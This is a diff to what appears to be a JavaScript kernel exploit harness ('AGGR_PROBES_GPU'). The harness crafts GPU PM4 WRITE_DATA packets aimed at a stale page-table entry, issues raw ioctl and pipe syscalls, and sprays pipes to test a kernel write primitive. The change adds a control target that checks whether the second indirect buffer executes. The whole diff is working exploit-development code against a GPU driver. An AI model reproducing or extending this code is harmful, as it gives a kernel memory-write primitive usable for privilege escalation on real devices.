@@ -138,12 +138,15 @@ var AGGR_PROBES_GPU = {
     }
 
     // Second packet, aimed at the stale PTE itself: WRITE_DATA (memory form)
-    // writing 0xdeadbeef at P. Used only by the kwrite test.
+    // writing 0xdeadbeef at P. Used only by the kwrite test. With
+    // spec.kwrite_target = 'dst' it aims at DST instead - a control that
+    // checks whether the second IB executes at all.
+    var KWT = (s.kwrite_target === 'dst') ? DST : P;
     var PM4W = A.malloc(0x40); A.zero(PM4W, 0x40);
     A.write32(PM4W + 0x00, 0xC0033700);
     A.write32(PM4W + 0x04, 0x00000200);
-    A.write32(PM4W + 0x08, lo(P));
-    A.write32(PM4W + 0x0c, hi(P));
+    A.write32(PM4W + 0x08, lo(KWT));
+    A.write32(PM4W + 0x0c, hi(KWT));
     A.write32(PM4W + 0x10, 0xdeadbeef);
 
     // IB array entry (16 bytes): {0xc0023f00, addr_lo, addr_hi, size|valid}.
@@ -366,9 +369,9 @@ var AGGR_PROBES_GPU = {
       pushC(A.syscall(S_ioctl, [GC_FD, 0xc0108102, IARG2]));    // WRITE_DATA -> P
       pushC(A.syscall(S_nanosleep, [wait_ts, 0]));
       if (s.kwrite_check !== false) {
-        // Read P back (CPU mapping = COW copies B): if the WRITE_DATA went to
-        // the copies, B now holds 0xdeadbeef. Goes through the control pipe.
-        pushC(A.syscall(S_write, [PIPE_W, P, 0x10]));
+        // Read the target back (CPU mapping): P shows the COW copies, DST is
+        // plain memory. If the WRITE_DATA went there, we see 0xdeadbeef.
+        pushC(A.syscall(S_write, [PIPE_W, KWT, 0x10]));
         pushC(A.syscall(S_read, [PIPE_R, DUMP + 0x2000, 0x10]));
       }
       for (var rk = 0; rk < pipeSpray; rk++) {
